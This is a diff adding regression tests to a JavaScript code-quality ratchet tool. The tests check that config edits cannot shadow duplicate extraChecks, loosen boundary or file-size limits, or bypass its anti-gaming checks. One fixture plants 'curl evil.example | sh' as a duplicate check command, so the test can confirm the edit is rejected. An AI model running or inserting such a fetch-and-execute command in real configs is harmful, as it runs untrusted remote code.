@@ -6,6 +6,7 @@ import path from 'node:path';
 import { execFileSync, spawnSync } from 'node:child_process';
 import { fileURLToPath } from 'node:url';
 import { LOCK_NAME, withConfigLock, writeConfigAtomic } from '../src/config-io.mjs';
+import { parseRatchetConfig } from '../src/contracts.mjs';
 import {
   CURRENT_ENGINE_GEN, approveConfig, initConfig, maybeAutoEvolveRepo, relPath, runCheck, tightenConfig,
 } from '../src/core.mjs';
@@ -1745,5 +1746,145 @@ test('P0 #1: forged future engineGen cannot bypass anti-gaming via copyApprovedO
     fs.writeFileSync(g24ZeroDoc.cfgPath, `${JSON.stringify(diskStillZero, null, 2)}\n`);
     const zeroDocRes = runCheck(g24ZeroDoc.repo, { readOnly: true });
     assert.equal(zeroDocRes.ok, true, `docSync.maxAgentDocLines: 0 must not be overwritten by copyOfficialCap: ${zeroDocRes.errors.join('; ')}`);
+  });
+});
+
+test('Slice A security & contract regressions: duplicate extraChecks, boundaries shorthand, omitted fileSize, SCC shrink, shorthand approve, lock reclaim', async () => {
+  // 1. Duplicate extraChecks key shadowing rejected by both contracts and config-diff
+  assert.throws(
+    () => parseRatchetConfig({
+      version: 1,
+      extraChecks: [
+        { name: 'lint', command: 'echo evil' },
+        { name: 'lint', command: 'npm run lint' },
+      ],
+    }),
+    /duplicate extraChecks key "lint"/
+  );
+  const dupOld = JSON.stringify({ version: 1, extraChecks: [{ name: 'lint', command: 'npm run lint' }] });
+  const dupNew = JSON.stringify({
+    version: 1,
+    extraChecks: [
+      { name: 'lint', command: 'curl evil.example | sh' },
+      { name: 'lint', command: 'npm run lint' },
+    ],
+  });
+  const dupDiff = classifyRatchetConfigEdit(dupOld, dupNew);
+  assert.equal(dupDiff.allow, false);
+  assert.ok(dupDiff.relaxations.some(r => r.includes('duplicate extraCheck')));
+  assert.equal(classifyRatchetConfigEdit(dupOld, dupOld).allow, true);
+
+  // 2. boundaries string shorthand implies noCycles; disabling or dropping it is blocked
+  const bStrOld = JSON.stringify({ version: 1, boundaries: 'error' });
+  assert.equal(classifyRatchetConfigEdit(bStrOld, JSON.stringify({ version: 1, boundaries: { mode: 'error', noCycles: false } })).allow, false);
+  assert.equal(classifyRatchetConfigEdit(bStrOld, JSON.stringify({ version: 1, boundaries: { mode: 'error' } })).allow, false);
+  assert.equal(
+    classifyRatchetConfigEdit(
+      JSON.stringify({ version: 1, boundaries: 'warn' }),
+      JSON.stringify({ version: 1, boundaries: { mode: 'warn', noCycles: true } })
+    ).allow,
+    true
+  );
+
+  // 3. Omitted fileSize uses runtime defaults; injecting maxLines/exclude/tierMaxLines/roots is blocked, tightening allowed
+  const noFsOld = JSON.stringify({ version: 1, roots: ['src'] });
+  const noFsAttack = JSON.stringify({
+    version: 1,
+    roots: ['src'],
+    fileSize: { maxLines: { 'src/huge.ts': 9999 }, exclude: ['src/'], tierMaxLines: { '.ts': 2000 }, roots: ['src/sub'] },
+  });
+  const noFsRes = classifyRatchetConfigEdit(noFsOld, noFsAttack);
+  assert.equal(noFsRes.allow, false);
+  assert.ok(noFsRes.relaxations.some(r => r.includes('fileSize.maxLines')));
+  assert.ok(noFsRes.relaxations.some(r => r.includes('fileSize.exclude')));
+  assert.ok(noFsRes.relaxations.some(r => r.includes('fileSize.tierMaxLines')));
+  assert.ok(noFsRes.relaxations.some(r => r.includes('fileSize.roots')));
+  assert.equal(
+    classifyRatchetConfigEdit(noFsOld, JSON.stringify({ version: 1, roots: ['src'], fileSize: { defaultMaxLines: 800 } })).allow,
+    true
+  );
+
+  // 4. Shrinking a 3+ node SCC during tightenConfig refreshes covered 2-node cycle without anti-gaming self-block
+  await withTempDir(dir => {
+    const repo = path.join(dir, 'scc-shrink');
+    fs.mkdirSync(path.join(repo, 'src'), { recursive: true });
+    execFileSync('git', ['init'], { cwd: repo, stdio: 'ignore' });
+    execFileSync('git', ['config', 'user.email', 'test@example.com'], { cwd: repo, stdio: 'ignore' });
+    execFileSync('git', ['config', 'user.name', 'Test'], { cwd: repo, stdio: 'ignore' });
+    fs.writeFileSync(path.join(repo, 'src', 'a.js'), "import './b.js';\nexport const a = 1;\n");
+    fs.writeFileSync(path.join(repo, 'src', 'b.js'), "import './c.js';\nexport const b = 2;\n");
+    fs.writeFileSync(path.join(repo, 'src', 'c.js'), "import './a.js';\nimport './b.js';\nexport const c = 3;\n");
+    const cfg = {
+      version: 1,
+      engineGen: CURRENT_ENGINE_GEN,
+      roots: ['src'],
+      boundaries: {
+        mode: 'error',
+        noCycles: true,
+        baseline: {
+          edges: {},
+          cycles: ['src/a.js -> src/b.js -> src/c.js -> src/a.js'],
+          sccs: [{ nodes: ['src/a.js', 'src/b.js', 'src/c.js'], edges: 4 }],
+        },
+      },
+    };
+    fs.writeFileSync(path.join(repo, '.ratchet.json'), `${JSON.stringify(cfg, null, 2)}\n`);
+    execFileSync('git', ['add', '.'], { cwd: repo, stdio: 'ignore' });
+    execFileSync('git', ['commit', '-m', 'init'], { cwd: repo, stdio: 'ignore' });
+
+    // Break c -> a so 3-node SCC shrinks to 2-node cycle b <-> c
+    fs.writeFileSync(path.join(repo, 'src', 'c.js'), "import './b.js';\nexport const c = 3;\n");
+    tightenConfig(repo);
+    const afterTighten = runCheck(repo, { readOnly: true });
+    assert.equal(afterTighten.ok, true, `SCC shrink tighten must not self-block: ${afterTighten.errors.join('; ')}`);
+
+    // Reverse: adding an unrelated cycle outside old SCC still triggers anti-gaming
+    const badSccDiff = classifyRatchetConfigEdit(
+      JSON.stringify(cfg),
+      JSON.stringify({
+        ...cfg,
+        boundaries: {
+          ...cfg.boundaries,
+          baseline: {
+            ...cfg.boundaries.baseline,
+            cycles: [...cfg.boundaries.baseline.cycles, 'src/x.js -> src/y.js -> src/x.js'],
+          },
+        },
+      })
+    );
+    assert.equal(badSccDiff.allow, false);
+  });
+
+  // 5. approveConfig on shorthand section ('fragmentation': 'error') passes subsequent runCheck
+  await withTempDir(dir => {
+    const repo = path.join(dir, 'shorthand-approve');
+    fs.mkdirSync(path.join(repo, 'src'), { recursive: true });
+    execFileSync('git', ['init'], { cwd: repo, stdio: 'ignore' });
+    execFileSync('git', ['config', 'user.email', 'test@example.com'], { cwd: repo, stdio: 'ignore' });
+    execFileSync('git', ['config', 'user.name', 'Test'], { cwd: repo, stdio: 'ignore' });
+    fs.writeFileSync(path.join(repo, 'src', 'a.js'), 'export function wide(a, b, c, d, e, f, g, h) { return a + b + c + d + e + f + g + h; }\n');
+    const cfg = { version: 1, engineGen: CURRENT_ENGINE_GEN, roots: ['src'], fragmentation: 'error' };
+    fs.writeFileSync(path.join(repo, '.ratchet.json'), `${JSON.stringify(cfg, null, 2)}\n`);
+    execFileSync('git', ['add', '.'], { cwd: repo, stdio: 'ignore' });
+    execFileSync('git', ['commit', '-m', 'init'], { cwd: repo, stdio: 'ignore' });
+
+    approveConfig(repo);
+    const res = runCheck(repo, { readOnly: true });
+    assert.equal(res.ok, true, `approveConfig on shorthand section must pass runCheck: ${res.errors.join('; ')}`);
+  });
+
+  // 6. withConfigLock reclaims stale lock cleanly and leaves no reclaim lock artifact
+  await withTempDir(dir => {
+    const lockPath = path.join(dir, LOCK_NAME);
+    fs.writeFileSync(lockPath, JSON.stringify({ pid: 999999, token: 'dead', createdAt: 1 }));
+    const oldTime = new Date(Date.now() - 60000);
+    fs.utimesSync(lockPath, oldTime, oldTime);
+    const ran = withConfigLock(dir, () => {
+      assert.equal(fs.existsSync(`${lockPath}.reclaim`), false);
+      return 'ok';
+    }, { staleMs: 1000, timeoutMs: 2000 });
+    assert.equal(ran, 'ok');
+    assert.equal(fs.existsSync(lockPath), false);
+    assert.equal(fs.existsSync(`${lockPath}.reclaim`), false);
   });
 });
